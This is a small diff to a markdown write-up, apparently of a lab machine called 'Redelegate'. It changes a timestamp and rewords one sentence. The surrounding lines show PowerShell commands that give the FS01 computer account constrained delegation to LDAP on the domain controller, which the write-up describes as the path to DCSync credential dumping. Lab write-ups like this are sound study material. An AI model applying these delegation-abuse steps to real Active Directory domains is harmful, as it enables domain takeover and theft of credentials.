@@ -2,7 +2,7 @@
 publish: true
 title: Redelegate
 created: 2026-12-28T23:02:25.211Z
-modified: 2026-12-31T01:14:36.966Z
+modified: 2026-12-31T01:15:40.861Z
 ---
 
 Initial Nmap Scan:
@@ -204,7 +204,7 @@ So we will go back to our Evil-Winrm session and abuse FS01 itself. We are going
 Set-ADAccountControl -Identity "FS01$" -TrustedToAuthForDelegation $True
 ```
 
-After that, we can specify the above can impersonate anyone, specifically when interacting with LDAP. (This is intentional because it is what gets us DCsync).
+After that, we can specify that the above account can impersonate anyone, specifically when interacting with LDAP. (This is intentional because it is what gets us DCsync).
 ```
 Set-ADObject -Identity "CN=FS01,CN=COMPUTERS,DC=REDELEGATE,DC=VL" -Add @{"msDS-AllowedToDelegateTo"="ldap/dc.redelegate.vl"}
 ```
